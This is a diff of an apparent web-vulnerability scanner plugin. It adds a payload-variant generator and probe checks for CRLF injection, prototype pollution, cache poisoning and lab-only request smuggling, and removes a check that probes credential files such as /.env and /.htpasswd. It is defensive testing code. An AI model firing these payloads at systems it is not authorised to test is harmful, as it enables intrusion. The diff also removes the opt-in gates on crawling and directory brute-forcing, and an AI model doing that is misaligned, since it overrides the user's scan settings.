+  normalized = normalized.replace(/\b[0-9a-f]{8}-[0-9a-f]{4}-[0-9a-f]{4}-[0-9a-f]{4}-[0-9a-f]{12}\b/gi, "<dynamic>");
+  normalized = normalized.replace(/("request(?:_)?id"\s*:\s*")[^"]+(")/gi, "$1<dynamic>$2");
+  normalized = normalized.replace(/\b(createdAt|updatedAt|timestamp)=<dynamic>/gi, "$1=<dynamic>");
+  normalized = normalized.replace(/\b(createdAt|updatedAt|timestamp)=\d{4}-\d{2}-\d{2}T[^ ]+/gi, "$1=<dynamic>");
+  for (const pattern of dynamicPatterns) normalized = normalized.replace(pattern, "<dynamic>");
+  return normalized;
+}
+
+// packages/backend/src/utils/bytes.ts
+var hasAtob = typeof atob === "function";
+var hasBtoa = typeof btoa === "function";
+function binaryStringToBytes(bin) {
+  const out = new Uint8Array(bin.length);
+  for (let i = 0; i < bin.length; i++) out[i] = bin.charCodeAt(i) & 255;
+  return out;
+}
+function bytesToBinaryString(bytes) {
+  let bin = "";
+  for (let i = 0; i < bytes.length; i++) bin += String.fromCharCode(bytes[i]);
+  return bin;
+}
+var B64_ALPHABET = "ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789+/";
+function manualBytesToBase64(bytes) {
+  let out = "";
+  for (let i = 0; i < bytes.length; i += 3) {
+    const b0 = bytes[i];
+    const b1 = i + 1 < bytes.length ? bytes[i + 1] : 0;
+    const b2 = i + 2 < bytes.length ? bytes[i + 2] : 0;
+    out += B64_ALPHABET[b0 >> 2];
+    out += B64_ALPHABET[(b0 & 3) << 4 | b1 >> 4];
+    out += i + 1 < bytes.length ? B64_ALPHABET[(b1 & 15) << 2 | b2 >> 6] : "=";
+    out += i + 2 < bytes.length ? B64_ALPHABET[b2 & 63] : "=";
+  }
+  return out;
+}
+function manualBase64ToBytes(b64) {
+  const clean = b64.replace(/[^A-Za-z0-9+/]/g, "");
+  const out = [];
+  for (let i = 0; i < clean.length; i += 4) {
+    const c0 = B64_ALPHABET.indexOf(clean[i]);
+    const c1 = B64_ALPHABET.indexOf(clean[i + 1]);
+    const c2 = i + 2 < clean.length ? B64_ALPHABET.indexOf(clean[i + 2]) : -1;
+    const c3 = i + 3 < clean.length ? B64_ALPHABET.indexOf(clean[i + 3]) : -1;
+    out.push(c0 << 2 | c1 >> 4);
+    if (c2 >= 0) out.push((c1 & 15) << 4 | c2 >> 2);
+    if (c3 >= 0) out.push((c2 & 3) << 6 | c3);
+  }
+  return Uint8Array.from(out);
+}
+function bytesToBase64(bytes) {
+  return hasBtoa ? btoa(bytesToBinaryString(bytes)) : manualBytesToBase64(bytes);
+}
+function base64ToBytes(b64) {
+  const normalized = b64.replace(/\s+/g, "");
+  return hasAtob ? binaryStringToBytes(atob(normalized)) : manualBase64ToBytes(normalized);
+}
+function bytesToBase64Url(bytes) {
+  return bytesToBase64(bytes).replace(/\+/g, "-").replace(/\//g, "_").replace(/=+$/, "");
+}
+function base64UrlToBytes(value) {
+  const b64 = value.replace(/-/g, "+").replace(/_/g, "/");
+  const padded = b64.padEnd(Math.ceil(b64.length / 4) * 4, "=");
+  return base64ToBytes(padded);
+}
+function bytesToHex(bytes) {
+  let out = "";
+  for (let i = 0; i < bytes.length; i++) out += bytes[i].toString(16).padStart(2, "0");
+  return out;
+}
+function utf8ToBytes(value) {
+  if (typeof TextEncoder === "function") return new TextEncoder().encode(value);
+  const escaped = encodeURIComponent(value);
+  const out = [];
+  for (let i = 0; i < escaped.length; i++) {
+    if (escaped[i] === "%") {
+      out.push(parseInt(escaped.substr(i + 1, 2), 16));
+      i += 2;
+    } else {
+      out.push(escaped.charCodeAt(i));
+    }
+  }
+  return Uint8Array.from(out);
+}
+function bytesToUtf8(bytes) {
+  if (typeof TextDecoder === "function") return new TextDecoder().decode(bytes);
+  let escaped = "";
+  for (let i = 0; i < bytes.length; i++) escaped += `%${bytes[i].toString(16).padStart(2, "0")}`;
+  return decodeURIComponent(escaped);
+}
+function utf8ToBase64(value) {
+  return bytesToBase64(utf8ToBytes(value));
+}
+function latin1ToBytes(value) {
+  const out = new Uint8Array(value.length);
+  for (let i = 0; i < value.length; i++) out[i] = value.charCodeAt(i) & 255;
+  return out;
+}
+function concatBytes(parts) {
+  let length = 0;
+  for (const part of parts) length += part.length;
+  const out = new Uint8Array(length);
+  let offset = 0;
+  for (const part of parts) {
+    out.set(part, offset);
+    offset += part.length;
+  }
+  return out;
+}
+function indexOfBytes(haystack, needle) {
+  if (needle.length === 0) return 0;
+  outer: for (let index = 0; index <= haystack.length - needle.length; index++) {
+    for (let offset = 0; offset < needle.length; offset++) {
+      if (haystack[index + offset] !== needle[offset]) continue outer;
+    }
+    return index;
+  }
+  return -1;
+}
+
+// packages/backend/src/utils/crypto-lite.ts
+function randomHex(nBytes) {
+  const bytes = new Uint8Array(nBytes);
+  const webcrypto = globalThis.crypto;
+  if (webcrypto?.getRandomValues) {
+    webcrypto.getRandomValues(bytes);
+  } else {
+    for (let i = 0; i < nBytes; i++) bytes[i] = Math.floor(Math.random() * 256);
+  }
+  return bytesToHex(bytes);
+}
+var K = new Uint32Array([
+  1116352408,
+  1899447441,
+  3049323471,
+  3921009573,
+  961987163,
+  1508970993,
+  2453635748,
+  2870763221,
+  3624381080,
+  310598401,
+  607225278,
+  1426881987,
+  1925078388,
+  2162078206,
+  2614888103,
+  3248222580,
+  3835390401,
+  4022224774,
+  264347078,
+  604807628,
+  770255983,
+  1249150122,
+  1555081692,
+  1996064986,
+  2554220882,
+  2821834349,
+  2952996808,
+  3210313671,
+  3336571891,
+  3584528711,
+  113926993,
+  338241895,
+  666307205,
+  773529912,
+  1294757372,
+  1396182291,
+  1695183700,
+  1986661051,
+  2177026350,
+  2456956037,
+  2730485921,
+  2820302411,
+  3259730800,
+  3345764771,
+  3516065817,
+  3600352804,
+  4094571909,
+  275423344,
+  430227734,
+  506948616,
+  659060556,
+  883997877,
+  958139571,
+  1322822218,
+  1537002063,
+  1747873779,
+  1955562222,
+  2024104815,
+  2227730452,
+  2361852424,
+  2428436474,
+  2756734187,
+  3204031479,
+  3329325298
+]);
+
+// packages/backend/src/evidence/sanitize.ts
+function newMarker(prefix) {
+  const normalized = prefix.toLowerCase().replace(/[^a-z0-9-]/g, "-").replace(/-+/g, "-").replace(/^-|-$/g, "") || "probe";
+  return `${normalized}-${randomHex(6)}`;
+}
+
+// packages/backend/src/payloads/generate.ts
+var ENCODINGS = ["raw", "url", "double-url", "base64"];
+function hash(value) {
+  let result4 = 2166136261;
+  for (let index = 0; index < value.length; index++) {
+    result4 ^= value.charCodeAt(index);
+    result4 = Math.imul(result4, 16777619);
+  }
+  return (result4 >>> 0).toString(16).padStart(8, "0");
+}
+function encode(value, encoding) {
+  if (encoding === "url") return encodeURIComponent(value);
+  if (encoding === "double-url") return encodeURIComponent(encodeURIComponent(value));
+  if (encoding === "base64") return utf8ToBase64(value);
+  return value;
+}
+function generateVariants(family, context, cap) {
+  if (cap <= 0) return [];
+  const variants = [];
+  const methods = context.methods ?? ["GET"];
+  const contentTypes = context.contentTypes ?? ["application/json"];
+  const channels = context.channels ?? ["http"];
+  const identities = context.identities ?? ["default"];
+  for (const baseValue of family.baseValues) {
+    for (const encoding of ENCODINGS) {
+      const value = encode(baseValue, encoding);
+      for (const method of methods) {
+        for (const contentType of contentTypes) {
+          for (const channel of channels) {
+            for (const identity of identities) {
+              const identityKey = `${family.id}|${baseValue}|${encoding}|${method}|${contentType}|${channel}|${identity}`;
+              variants.push({
+                id: hash(identityKey),
+                family: family.id,
+                value,
+                encoding,
+                method,
+                contentType,
+                channel,
+                identity,
+                risk: family.risk,
+                oracle: family.oracle,
+                negativeControl: family.negativeControl,
+                maxRequests: family.maxRequests
+              });
+            }
+          }
+        }
+      }
+    }
+  }
+  variants.sort((left, right) => hash(`${context.seed}|${left.id}`).localeCompare(hash(`${context.seed}|${right.id}`)));
+  return variants.slice(0, cap);
+}
+
+// packages/backend/src/checks/_shared/differential.ts
+function createDifferentialCheck(config) {
+  return defineCheck(({ step }) => {
+    step("findParameters", (state, context) => {
+      const params = extractParameters2(context);
+      if (params.length === 0) return done({ state });
+      const generated = config.family ? generateVariants(
+        config.family,
+        { seed: context.config.motor?.seed ?? "offensia" },
+        Math.min(context.config.motor?.maxVariantsPerFamily ?? config.family.maxRequests, config.family.maxRequests)
+      ).map((variant) => variant.value) : [];
+      return continueWith({
+        nextStep: "measureBaseline",
+        state: { ...state, params, payloads: [...config.payloads, ...generated], currentParamIndex: 0, currentPayloadIndex: 0, baselineBody: "", baselineTime: 0 }
+      });
+    });
+    step("measureBaseline", async (state, context) => {
+      const param = state.params[state.currentParamIndex];
+      if (!param) return done({ state });
+      const startedAt = Date.now();
+      const { response } = await context.sdk.requests.send(param.inject(param.value));
+      const baselineTime = Date.now() - startedAt;
+      const baselineBody = normalizeBody(response?.getBody()?.toText() ?? "");
+      return continueWith({
+        nextStep: "testPayloads",
+        state: { ...state, baselineBody, baselineTime, currentPayloadIndex: 0 }
+      });
+    });
+    step("testPayloads", async (state, context) => {
+      const param = state.params[state.currentParamIndex];
+      if (!param) return done({ state });
+      if (state.currentPayloadIndex >= state.payloads.length) {
+        const nextParamIndex = state.currentParamIndex + 1;
+        if (nextParamIndex >= state.params.length) return done({ state });
+        return continueWith({
+          nextStep: "measureBaseline",
+          state: { ...state, currentParamIndex: nextParamIndex, currentPayloadIndex: 0 }
+        });
+      }
+      const marker = newMarker(config.id);
+      const payload = state.payloads[state.currentPayloadIndex].replaceAll("\xA7MARK", marker);
+      const startedAt = Date.now();
+      const { request, response } = await context.sdk.requests.send(param.inject(payload));
+      const timeDelta = Date.now() - startedAt - state.baselineTime;
+      const body = response?.getBody()?.toText() ?? "";
+      const finding = config.evaluate?.({
+        context,
+        param,
+        payload,
+        baselineBody: state.baselineBody,
+        body: normalizeBody(body),
+        requestID: request.getId(),
+        status: response?.getCode(),
+        getHeader: (name) => response?.getHeader(name),
+        timeDelta,
+        marker
+      });
+      if (config.verify) {
+        return continueWith({
+          nextStep: "verify",
+          state: { ...state, marker, candidate: finding }
+        });
+      }
+      if (finding) return done({ findings: [finding], state });
+      return continueWith({
+        nextStep: "testPayloads",
+        state: { ...state, currentPayloadIndex: state.currentPayloadIndex + 1 }
+      });
+    });
+    step("verify", async (state, context) => {
+      if (!config.verify) return done({ state });
+      const param = state.params[state.currentParamIndex];
+      if (!param) return done({ state });
+      const { request, response } = await context.sdk.requests.send(param.inject(param.value));
+      const finding = config.verify({
+        context,
+        param,
+        payload: state.payloads[state.currentPayloadIndex] ?? "",
+        baselineBody: state.baselineBody,
+        body: normalizeBody(response?.getBody()?.toText() ?? ""),
+        requestID: request.getId(),
+        status: response?.getCode(),
+        getHeader: (name) => response?.getHeader(name),
+        timeDelta: 0,
+        marker: state.marker
+      });
+      return done({ findings: finding ? [finding] : void 0, state });
+    });
+    return {
+      metadata: {
+        id: config.id,
+        name: config.name,
+        description: config.description,
+        type: "active",
+        tags: config.tags,
+        severities: config.severities,
+        aggressivity: { minRequests: 1, maxRequests: config.payloads.length + (config.family?.maxRequests ?? 0) + 1 }
+      },
+      dedupeKey: keyStrategy().withMethod().withHost().withPort().withPath().build(),
+      initState: () => ({ params: [], payloads: config.payloads, currentParamIndex: 0, currentPayloadIndex: 0, baselineBody: "", baselineTime: 0, marker: "" }),
+      when: config.when ?? ((target) => hasParameters(target))
+    };
+  });
+}
+
+// packages/backend/src/checks/_shared/header-check.ts
+function createHeaderDifferentialCheck(config) {
+  return defineCheck(({ step }) => {
+    step("baseline", async (state, context) => {
+      const { response } = await context.sdk.requests.send(context.target.request.toSpec());
+      return continueWith({
+        nextStep: "probe",
+        state: {
+          ...state,
+          baselineBody: normalizeBody(response?.getBody()?.toText() ?? ""),
+          status: response?.getCode(),
+          getHeader: (name) => response?.getHeader(name),
+          marker: newMarker(config.id)
+        }
+      });
+    });
+    step("probe", async (state, context) => {
+      const spec = context.target.request.toSpec();
+      for (const [name, value] of Object.entries(config.headers)) spec.setHeader(name, value.replaceAll("\xA7MARK", state.marker));
+      if (config.path) spec.setPath(config.path.replaceAll("\xA7MARK", state.marker));
+      const { response } = await context.sdk.requests.send(spec);
+      return continueWith({
+        nextStep: "clean",
+        state: {
+          ...state,
+          probeBody: normalizeBody(response?.getBody()?.toText() ?? ""),
+          status: response?.getCode(),
+          getHeader: (name) => response?.getHeader(name)
+        }
+      });
+    });
+    step("clean", async (state, context) => {
+      const { response } = await context.sdk.requests.send(context.target.request.toSpec());
+      const finding = config.evaluate({
+        context,
+        baselineBody: state.baselineBody,
+        probeBody: state.probeBody,
+        cleanBody: normalizeBody(response?.getBody()?.toText() ?? ""),
+        requestID: context.target.request.getId(),
+        status: response?.getCode(),
+        getHeader: (name) => response?.getHeader(name),
+        marker: state.marker
+      });
+      return done({ findings: finding ? [finding] : void 0, state });
+    });
+    return {
+      metadata: {
+        id: config.id,
+        name: config.name,
+        description: config.description,
+        type: "active",
+        tags: config.tags,
+        severities: config.severities,
+        aggressivity: { minRequests: 3, maxRequests: 3 }
+      },
+      dedupeKey: keyStrategy().withMethod().withHost().withPort().withPath().build(),
+      initState: () => ({ baselineBody: "", probeBody: "", getHeader: () => void 0, marker: "" })
+    };
+  });
+}
+
+// packages/backend/src/services/protocol/raw-http.ts
+var RawHttpClient = class {
+  constructor(config, allowedHosts) {
+    this.config = config;
+    this.allowedHosts = allowedHosts;
+  }
+  async sendRaw(_input) {
+    void this.config;
+    void this.allowedHosts;
+    throw new Error("Raw TCP sockets are not available in the Caido sandbox runtime");
+  }
 };
 
 // packages/backend/src/checks/tags.ts
@@ -1212,268 +1805,96 @@ var Tags = {
   XPATH: "xpath",
   ACCESS_CONTROL: "access-control",
   DIRECTORY_LISTING: "directory-listing",
-  SUBDOMAIN_TAKEOVER: "subdomain-takeover"
+  SUBDOMAIN_TAKEOVER: "subdomain-takeover",
+  EOL: "end-of-life",
+  OUTDATED_COMPONENT: "outdated-component",
+  MEMORY_CORRUPTION: "memory-corruption",
+  RECON: "recon"
 };
 
-// packages/backend/src/checks/backup-files/index.ts
-function buildProbes(basePath) {
-  const suffixes = [".bak", ".old", ".orig", ".save", ".swp", ".tmp", "~", ".copy"];
-  const probes = [];
-  for (const suffix of suffixes) {
-    probes.push({
-      path: basePath + suffix,
-      severity: Severity.MEDIUM,
-      description: `Backup file \`${basePath + suffix}\``
-    });
-  }
-  const sensitiveFiles = [
-    { path: "/.git/HEAD", severity: Severity.HIGH, description: "Exposed Git repository metadata" },
-    { path: "/.svn/entries", severity: Severity.HIGH, description: "Exposed SVN repository metadata" },
-    { path: "/.env", severity: Severity.HIGH, description: "Exposed environment configuration file" },
-    { path: "/.env.local", severity: Severity.HIGH, description: "Exposed local environment file" },
-    { path: "/.env.production", severity: Severity.HIGH, description: "Exposed production environment file" },
-    { path: "/wp-config.php.bak", severity: Severity.HIGH, description: "WordPress config backup" },
-    { path: "/config.php.bak", severity: Severity.HIGH, description: "PHP config backup" },
-    { path: "/database.yml", severity: Severity.HIGH, description: "Exposed database configuration" },
-    { path: "/config/database.yml", severity: Severity.HIGH, description: "Exposed Rails database configuration" },
-    { path: "/.htpasswd", severity: Severity.HIGH, description: "Exposed HTTP authentication credentials" },
-    { path: "/server-status", severity: Severity.MEDIUM, description: "Apache server-status page" },
-    { path: "/server-info", severity: Severity.MEDIUM, description: "Apache server-info page" }
-  ];
-  probes.push(...sensitiveFiles);
-  return probes;
+// packages/backend/src/checks/_definitions/intermediary.ts
+function result(input, name, description, severity, validationStatus) {
+  return { name, description, severity, validationStatus, correlation: { requestID: input.requestID, locations: [] } };
 }
-var backup_files_default = defineCheck(({ step }) => {
-  step("getBaseline", async (state, context) => {
-    const basePath = context.target.request.getPath();
-    const probes = buildProbes(basePath);
-    const baselineSpec = context.target.request.toSpec();
-    baselineSpec.setPath("/nonexistent_baseline_" + Math.random().toString(36).substring(2, 10));
-    try {
-      const { response } = await context.sdk.requests.send(baselineSpec);
-      const baselineBodyLength = response?.getBody()?.toText()?.length ?? 0;
-      const baselineStatus = response?.getCode() ?? 404;
-      return continueWith({
-        nextStep: "probeFiles",
-        state: { probes, baselineBodyLength, baselineStatus }
-      });
-    } catch {
-      return continueWith({
-        nextStep: "probeFiles",
-        state: { probes, baselineBodyLength: 0, baselineStatus: 404 }
-      });
-    }
-  });
-  step("probeFiles", async (state, context) => {
-    if (state.probes.length === 0) {
-      return done({ state });
-    }
-    const [current, ...remaining] = state.probes;
-    if (current === void 0) {
-      return done({ state });
-    }
-    try {
-      const spec = context.target.request.toSpec();
-      spec.setPath(current.path);
-      const { request, response } = await context.sdk.requests.send(spec);
-      if (response !== void 0) {
-        const statusCode = response.getCode();
-        const body = response.getBody()?.toText();
-        if (statusCode === 200 && body !== void 0 && body.length > 0 && Math.abs(body.length - state.baselineBodyLength) > 50) {
-          return done({
-            findings: [
-              {
-                name: `Sensitive File Discovered: ${current.path}`,
-                description: `${current.description} is accessible.
-
-**Path:** \`${current.path}\`
-**Response size:** ${body.length} bytes
-**Baseline 404 size:** ${state.baselineBodyLength} bytes`,
-                severity: current.severity,
-                correlation: {
-                  requestID: request.getId(),
-                  locations: []
-                }
-              }
-            ],
-            state: { ...state, probes: remaining }
-          });
-        }
-      }
-    } catch {
-    }
-    return continueWith({
-      nextStep: "probeFiles",
-      state: { ...state, probes: remaining }
-    });
-  });
-  return {
-    metadata: {
-      id: "backup-files",
-      name: "Backup & Sensitive File Discovery",
-      description: "Discovers backup files, version control metadata, and sensitive configuration files",
-      type: "active",
-      tags: [Tags.INFORMATION_DISCLOSURE, Tags.SENSITIVE_DATA],
-      severities: [Severity.MEDIUM, Severity.HIGH],
-      aggressivity: {
-        minRequests: 2,
-        maxRequests: 25
-      }
-    },
-    dedupeKey: keyStrategy().withHost().withPort().withBasePath().build(),
-    initState: () => ({
-      probes: [],
-      baselineBodyLength: 0,
-      baselineStatus: 404
-    })
-  };
+var cachePoisoning = createHeaderDifferentialCheck({
+  id: "cache-poisoning",
+  name: "Web Cache Poisoning and Deception",
+  description: "Requires a poisoned response in a clean request after a cache hit",
+  tags: [Tags.WEB_CACHE],
+  severities: [Severity.HIGH],
+  headers: { "X-Forwarded-Host": "\xA7MARK" },
+  path: "/cache/\xA7MARK.css",
+  evaluate: (input) => input.cleanBody.includes("poisoned") && input.cleanBody === input.probeBody && (input.getHeader("X-Cache")?.join(" ").toLowerCase().includes("hit") ?? false) ? result(input, "Web cache poisoning confirmed", "The clean request received the poisoned response after a cache hit. Cache buster is required in production.", Severity.HIGH, "validated") : void 0
 });
-
-// packages/backend/src/checks/cache-poisoning/index.ts
-var CACHE_POISON_TESTS = [
-  {
-    header: "X-Forwarded-Host",
-    value: "evil-cache-test.example.com",
-    description: "X-Forwarded-Host reflected in cached response"
-  },
-  {
-    header: "X-Original-URL",
-    value: "/evil-cache-test",
-    description: "X-Original-URL reflected in cached response"
-  },
-  {
-    header: "X-Rewrite-URL",
-    value: "/evil-cache-test",
-    description: "X-Rewrite-URL reflected in cached response"
-  },
-  {
-    header: "X-Forwarded-Scheme",
-    value: "nothttps",
-    description: "X-Forwarded-Scheme reflected in cached response"
-  }
-];
-var cache_poisoning_default = defineCheck(({ step }) => {
-  step("testHeaders", async (state, context) => {
-    if (state.currentTestIndex >= CACHE_POISON_TESTS.length) {
-      return done({ state });
-    }
-    const test = CACHE_POISON_TESTS[state.currentTestIndex];
-    if (test === void 0) {
-      return done({ state });
-    }
-    const poisonSpec = context.target.request.toSpec();
-    poisonSpec.setHeader(test.header, test.value);
-    try {
-      await context.sdk.requests.send(poisonSpec);
-    } catch {
-      return continueWith({
-        nextStep: "testHeaders",
-        state: { currentTestIndex: state.currentTestIndex + 1 }
-      });
-    }
-    const verifySpec = context.target.request.toSpec();
-    const { request: verifyReq, response: verifyResp } = await context.sdk.requests.send(verifySpec);
-    if (verifyResp !== void 0) {
-      const body = verifyResp.getBody()?.toText() ?? "";
-      const headers = verifyResp.getHeaders();
-      const allHeaderValues = Object.values(headers).flat().join(" ");
-      const fullResponse = body + " " + allHeaderValues;
-      if (fullResponse.includes(test.value)) {
-        return done({
-          findings: [
-            {
-              name: `Web Cache Poisoning via ${test.header}`,
-              description: `The unkeyed header \`${test.header}\` is reflected in the cached response. A clean follow-up request (without the header) still returns the injected value \`${test.value}\`.
-
-**Header injected:**
-\`\`\`
-${test.header}: ${test.value}
-\`\`\`
-
-**${test.description}**
-
-This allows an attacker to poison the cache and serve malicious content to other users.`,
-              severity: Severity.HIGH,
-              correlation: {
-                requestID: verifyReq.getId(),
-                locations: []
-              }
-            }
-          ],
-          state
-        });
-      }
-    }
-    return continueWith({
-      nextStep: "testHeaders",
-      state: { currentTestIndex: state.currentTestIndex + 1 }
-    });
-  });
-  return {
-    metadata: {
-      id: "cache-poisoning",
-      name: "Web Cache Poisoning",
-      description: "Detects web cache poisoning via unkeyed headers such as X-Forwarded-Host, X-Original-URL, X-Rewrite-URL, and X-Forwarded-Scheme",
-      type: "active",
-      tags: [Tags.WEB_CACHE],
-      severities: [Severity.HIGH],
-      aggressivity: {
-        minRequests: 2,
-        maxRequests: CACHE_POISON_TESTS.length * 2
-      }
-    },
-    dedupeKey: keyStrategy().withHost().withPort().withPath().build(),
-    initState: () => ({
-      currentTestIndex: 0
-    })
-  };
+var crlfInjection = createDifferentialCheck({
+  id: "crlf-injection",
+  name: "CRLF and Response Header Injection",
+  description: "Requires a new raw response header instead of reflected input",
+  tags: [Tags.CRLF],
+  severities: [Severity.HIGH],
+  payloads: ["%0d%0aX-Injected:\xA7MARK"],
+  evaluate: (input) => (input.getHeader("X-Injected")?.length ?? 0) > 0 ? result(input, "CRLF response header injection", `The response contains a new X-Injected header.`, Severity.HIGH, "validated") : void 0
 });
-
-// packages/backend/src/checks/clickjacking-header/index.ts
-var clickjacking_header_default = defineCheck(({ step }) => {
-  step("checkFraming", (state, context) => {
-    const { response, request } = context.target;
-    if (response === void 0) {
-      return done({ state });
-    }
-    const contentType = response.getHeader("content-type")?.[0]?.toLowerCase();
-    if (contentType === void 0 || !contentType.includes("text/html")) {
-      return done({ state });
-    }
-    const xFrameOptions = response.getHeader("x-frame-options")?.[0];
-    const csp = response.getHeader("content-security-policy")?.[0];
-    const hasFrameAncestors = csp !== void 0 && csp.toLowerCase().includes("frame-ancestors");
-    if (xFrameOptions === void 0 && !hasFrameAncestors) {
-      return done({
-        findings: [
-          {
-            name: "Clickjacking: Missing Frame Protection",
-            description: "This HTML response includes neither an `X-Frame-Options` header nor a CSP `frame-ancestors` directive. The page can therefore be embedded in an attacker-controlled `<iframe>`, enabling clickjacking (UI redressing) attacks where a victim is tricked into interacting with the hidden framed page.\n\n**Remediation:** Set `X-Frame-Options: DENY` (or `SAMEORIGIN`) and/or a CSP `frame-ancestors 'self'` directive.",
-            severity: Severity.MEDIUM,
-            correlation: { requestID: request.getId(), locations: [] }
-          }
-        ],
-        state
-      });
-    }
-    return done({ state });
+var prototypePollution = createDifferentialCheck({
+  id: "prototype-pollution",
+  name: "Prototype Pollution",
+  description: "Requires a ghost property or safe gadget after the probe",
+  tags: [Tags.PROTOTYPE_POLLUTION],
+  severities: [Severity.HIGH],
+  payloads: ['{"__proto__":{"polluted":true}}'],
+  verify: (input) => input.body.includes('"polluted":true') && !input.baselineBody.includes('"polluted":true') ? result(input, "Prototype pollution confirmed", "A property that was not present in the baseline appeared after the probe.", Severity.HIGH, "validated") : void 0
+});
+function desyncOracle(input) {
+  return input.lab && input.baseline !== input.ambiguous && input.ambiguous.includes("SMUGGLED");
+}
+var httpSmuggling = defineCheck(({ step }) => {
+  step("rawDesync", async (state, context) => {
+    if (!context.config.motor?.lab.enabled || !context.config.motor.lab.allowRawDesync) return done({ state });
+    const client = new RawHttpClient(context.config.motor.lab, [context.target.request.getHost()]);
+    const host = context.target.request.getHost();
+    const port = context.target.request.getPort();
+    const tls = context.target.request.getTls();
+    const baseline = await client.sendRaw({
+      host,
+      port,
+      tls,
+      timeoutMs: 2e3,
+      bytes: utf8ToBytes(`GET / HTTP/1.1\r
+Host: ${host}\r
+Content-Length: 0\r
+\r
+`)
+    });
+    const ambiguous = await client.sendRaw({
+      host,
+      port,
+      tls,
+      timeoutMs: 2e3,
+      bytes: utf8ToBytes(`POST / HTTP/1.1\r
+Host: ${host}\r
+Content-Length: 4\r
+Transfer-Encoding: chunked\r
+\r
+1\r
+Z\r
+Q`)
+    });
+    const finding = desyncOracle({ baseline: bytesToUtf8(baseline), ambiguous: bytesToUtf8(ambiguous), lab: true }) ? result({ requestID: context.target.request.getId() }, "HTTP request smuggling parser differential", "Front-end and back-end responses differ for the ambiguous request in lab.", Severity.CRITICAL, "validated") : void 0;
+    return done({ findings: finding ? [finding] : void 0, state: { response: bytesToUtf8(ambiguous) } });
   });
   return {
     metadata: {
-      id: "clickjacking-header",
-      name: "Missing Clickjacking Protection",
-      description: "Detects HTML pages that lack both X-Frame-Options and CSP frame-ancestors, leaving them vulnerable to clickjacking",
-      type: "passive",
-      tags: [Tags.CLICKJACKING, Tags.X_FRAME_OPTIONS],
-      severities: [Severity.MEDIUM],
-      aggressivity: {
-        minRequests: 0,
-        maxRequests: 0
-      }
+      id: "http-smuggling",
+      name: "HTTP Request Smuggling / Desync",
+      description: "Detects parser differentials using exact raw HTTP only in lab",
+      type: "active",
+      tags: [Tags.HTTP_SMUGGLING],
+      severities: [Severity.CRITICAL],
+      aggressivity: { minRequests: 2, maxRequests: 2 },
+      requiredCapabilities: ["raw-socket", "lab"]
     },
-    dedupeKey: keyStrategy().withHost().withPort().withPath().build(),
-    initState: () => ({}),
-    when: (target) => target.response !== void 0
+    dedupeKey: keyStrategy().withMethod().withHost().withPort().withPath().build(),
+    initState: () => ({ response: "" })
   };
 });
 
@@ -1481,12 +1902,12 @@ var clickjacking_header_default = defineCheck(({ step }) => {
 function entropy(value) {
   const counts = /* @__PURE__ */ new Map();
   for (const char of value) counts.set(char, (counts.get(char) ?? 0) + 1);
-  let result = 0;
+  let result4 = 0;
   for (const count of counts.values()) {
     const probability = count / value.length;
-    result -= probability * Math.log2(probability);
+    result4 -= probability * Math.log2(probability);
   }
-  return result;
+  return result4;
 }
 function plausibleGenericSecret(match) {
   const value = /[:=]\s*['"]?([A-Za-z0-9_\-!@#$%+/=]{12,})/.exec(match)?.[1];
@@ -4310,32 +4731,28 @@ var content_discovery_default = defineCheck(({ step }) => {
         return "";
       }
     };
-    const robots = context.config.allowCrawling ? await fetchText("/robots.txt") : "";
-    const sitemap = context.config.allowCrawling ? await fetchText("/sitemap.xml") : "";
+    const robots = await fetchText("/robots.txt");
+    const sitemap = await fetchText("/sitemap.xml");
     const limit = limitForAggressivity(context.config.aggressivity);
     const profile = context.config.profile;
     const crawlCap = profile === "bug-bounty" ? 250 : profile === "try-harder" ? 160 : profile === "aggressive" ? 100 : profile === "medium" ? 60 : 30;
-    const declared = context.config.allowCrawling ? discoveryCandidates(robots, sitemap, origin, crawlCap) : [];
+    const declared = discoveryCandidates(robots, sitemap, origin, crawlCap);
     const seen = new Set(declared.map((item) => item.path));
     const candidates = [...declared];
     const maxDepth = profile === "bug-bounty" ? 5 : profile === "try-harder" ? 4 : context.config.aggressivity === ScanAggressivity.HIGH ? 3 : context.config.aggressivity === ScanAggressivity.MEDIUM ? 2 : 1;
-    if (context.config.allowCrawling) {
-      const startBody = context.target.response?.getBody()?.toText() ?? "";
-      for (const item of htmlCandidates(startBody, target.getPath(), origin, crawlCap)) {
-        if (!seen.has(item.path)) {
-          seen.add(item.path);
-          candidates.push({ ...item, depth: 1 });
-        }
+    const startBody = context.target.response?.getBody()?.toText() ?? "";
+    for (const item of htmlCandidates(startBody, target.getPath(), origin, crawlCap)) {
+      if (!seen.has(item.path)) {
+        seen.add(item.path);
+        candidates.push({ ...item, depth: 1 });
       }
     }
-    if (context.config.allowDirectoryBruteforce) {
-      for (const word of WORDLIST.slice(0, limit)) {
-        const path = `/${word.replace(/^\/+/, "")}`;
-        if (/\/(?:logout|signout|delete|remove|destroy|reset|unsubscribe)(?:\/|$)/i.test(path)) continue;
-        if (!seen.has(path)) {
-          seen.add(path);
-          candidates.push({ path, source: "wordlist" });
-        }
+    for (const word of WORDLIST.slice(0, limit)) {
+      const path = `/${word.replace(/^\/+/, "")}`;
+      if (/\/(?:logout|signout|delete|remove|destroy|reset|unsubscribe)(?:\/|$)/i.test(path)) continue;
+      if (!seen.has(path)) {
+        seen.add(path);
+        candidates.push({ path, source: "wordlist" });
       }
     }
     return continueWith({
@@ -4371,7 +4788,7 @@ var content_discovery_default = defineCheck(({ step }) => {
         const status = response.getCode();
         const body = response.getBody()?.toText() ?? "";
         const bodyLen = body.length;
-        if (context.config.allowCrawling && status >= 300 && status < 400 && (candidate.depth ?? 0) < state.maxDepth) {
+        if (status >= 300 && status < 400 && (candidate.depth ?? 0) < state.maxDepth) {
           const location = response.getHeader("Location")?.[0];
           const redirected = location && localPath(location, state.origin, url.href);
           if (redirected && !nextState.candidates.some((item) => item.path === redirected)) {
@@ -4384,10 +4801,10 @@ var content_discovery_default = defineCheck(({ step }) => {
         }
         if (status === 200 && !(state.baselineStatus === 200 && state.baselineLength !== void 0 && Math.abs(bodyLen - state.baselineLength) < 32)) {
           const contentType = response.getHeader("Content-Type")?.[0]?.toLowerCase() ?? "";
-          if (context.config.allowCrawling && url.search && source !== "wordlist" && (contentType.includes("html") || contentType.includes("json") || contentType.includes("xml"))) {
+          if (url.search && source !== "wordlist" && (contentType.includes("html") || contentType.includes("json") || contentType.includes("xml"))) {
             context.runtime.discovery.enqueue(request.getId());
           }
